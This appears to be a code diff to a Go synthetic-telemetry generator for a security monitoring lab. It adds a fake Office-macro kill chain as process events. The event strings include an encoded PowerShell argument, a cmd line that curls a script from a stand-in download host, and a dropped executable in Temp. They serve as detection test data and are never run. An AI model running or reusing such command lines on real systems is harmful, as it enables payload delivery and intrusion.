@@ -95,8 +95,9 @@ func main() {
 
 	/* 2+3. enroll the synthetic hosts — one single-use code per host */
 	hostsState := make([]hostState, 0, *hosts)
+	runTag := time.Now().UTC().Format("150405")
 	for i := 1; i <= *hosts; i++ {
-		hostname := fmt.Sprintf("LAB-GEN-%02d", i)
+		hostname := fmt.Sprintf("LAB-GEN-%s-%02d", runTag, i)
 
 		code, body, err = call("POST", "/api/enrollment/codes", jwt, map[string]int{"ttlMinutes": 30})
 		if err != nil || code != 201 {
@@ -131,6 +132,13 @@ func main() {
 	/* 4. stream heartbeats + events via the service token */
 	svc := envOr("AEGIS_INGEST_TOKEN", "dev-only-ingest-token")
 	eventTypes := []string{"host_metrics", "file_write", "net_connect", "process_create", "logon"}
+	// process tree for the Phase 4 graph: WINWORD → script → shell chain
+	tree := [][3]string{
+		{"C:\\Windows\\explorer.exe", "C:\\Program Files\\Microsoft Office\\WINWORD.EXE", "quarterly-report.docm"},
+		{"C:\\Program Files\\Microsoft Office\\WINWORD.EXE", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "-enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA"},
+		{"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "C:\\Windows\\System32\\cmd.exe", "/c curl http://cdn-updates-service.net/p.sh"},
+		{"C:\\Windows\\System32\\cmd.exe", "C:\\Windows\\Temp\\rsash.exe", ""},
+	}
 	round := 0
 	for {
 		round++
@@ -156,12 +164,26 @@ func main() {
 				}
 			}
 
+			var events []map[string]any
+			// full kill-chain walk each cycle: explorer → WINWORD → powershell → cmd → rsash
+			treeBase := time.Now().UTC().Add(-10 * time.Minute)
+			for ti, step := range tree {
+				ts := treeBase.Add(time.Duration(ti) * time.Minute)
+				events = append(events, map[string]any{"endpointId": h.id, "type": "process_create",
+					"ts": ts.Format(time.RFC3339Nano),
+					"label": step[1] + " " + step[2],
+					"payload": map[string]any{
+						"generator": "eventgen", "synthetic": true,
+						"Image": step[1], "ParentImage": step[0], "CommandLine": step[2],
+						"User": `CORP\svc_backup`,
+					}})
+			}
 			t := eventTypes[rng.Intn(len(eventTypes))]
-			ev := map[string]any{"endpointId": h.id, "type": t, "label": labelFor(t, rng), "payload": map[string]any{
+			events = append(events, map[string]any{"endpointId": h.id, "type": t, "label": labelFor(t, rng), "payload": map[string]any{
 				"generator": "eventgen", "synthetic": true, "round": round,
 				"cpuPct": fl(h.cpu), "memPct": fl(h.mem), "diskPct": fl(h.disk),
-			}}
-			batch, _ := json.Marshal(map[string]any{"events": []any{ev}})
+			}})
+			batch, _ := json.Marshal(map[string]any{"events": events})
 			req, _ = http.NewRequest("POST", *apiURL+"/api/ingest/events", bytes.NewReader(batch))
 			req.Header.Set("Content-Type", "application/json")
 			req.Header.Set("Authorization", "Bearer "+svc)
